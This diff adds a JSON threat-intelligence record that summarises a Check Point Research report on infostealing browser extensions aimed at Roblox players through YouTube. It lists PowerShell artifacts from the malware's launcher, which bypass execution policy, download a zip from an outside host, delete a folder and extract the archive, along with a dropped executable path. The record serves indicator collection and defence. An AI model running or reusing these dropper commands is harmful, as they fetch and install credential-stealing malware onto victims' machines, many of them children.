@@ -1,0 +1,50 @@
+{
+ "id": "2026-12-04-checkpoint-hidden-infostealers-in-browser-extensions-a-youtube-campaign",
+ "source": "checkpoint",
+ "sourceName": "Check Point Research",
+ "title": "Hidden Infostealers in Browser Extensions: A YouTube Campaign Targeting Roblox Players",
+ "url": "https://research.checkpoint.com/2026/hidden-infostealers-in-browser-extensions-a-youtube-campaign-targeting-roblox-players/",
+ "published": "2026-12-04",
+ "summary": "Research by: Alexey Bukhteyev Key Takeaways Introduction Roblox is one of the world’s largest online gaming platforms, where users can play games and create their own. It has 123 million daily active users. Among users who completed age checks, 35% are under 13. Like many gamers, Roblox players look for ways to gain an advantage […]",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Set-ExecutionPolicy Bypass -Scope Process -Force",
+   "section": "Beyond the Browser: A Launcher with a Hidden Payload"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Invoke-WebRequest \"https://multiroblox.cc/multiroblox.zip\" -OutFile $zip",
+   "section": "Beyond the Browser: A Launcher with a Hidden Payload"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Remove-Item $dst -Recurse -Force -ErrorAction SilentlyContinue",
+   "section": "Beyond the Browser: A Launcher with a Hidden Payload"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "New-Item -ItemType Directory -Path $dst -Force | Out-Null",
+   "section": "Beyond the Browser: A Launcher with a Hidden Payload"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Expand-Archive $zip -DestinationPath $dst -Force",
+   "section": "Beyond the Browser: A Launcher with a Hidden Payload"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "%LOCALAPPDATA%\\RobloxPlayerLauncher\\RobloxPlayerBeta.exe",
+   "section": "Beyond the Browser: A Launcher with a Hidden Payload"
+  }
+ ]
+}
